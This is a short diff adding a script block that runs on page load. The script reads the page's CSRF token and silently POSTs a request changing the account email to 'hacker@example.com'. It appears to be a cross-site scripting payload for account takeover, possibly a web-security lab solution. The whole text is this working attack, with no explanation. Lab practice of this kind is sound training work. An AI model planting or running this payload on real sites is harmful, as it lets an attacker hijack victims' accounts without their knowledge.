@@ -1,0 +1,15 @@
+<script>
+    window.addEventListener('DOMContentLoaded', function() {
+    var token = document.getElementsByName('csrf')[0].value;
+
+    var dat= new FormData();
+    dat.append('csrf',token)
+    dat.append('email','hacker@example.com');
+
+    fetch('/my-account/change-email', {
+        method:'POST',
+        mode:'no-cors',
+        body:dat
+    });
+});
+</script>
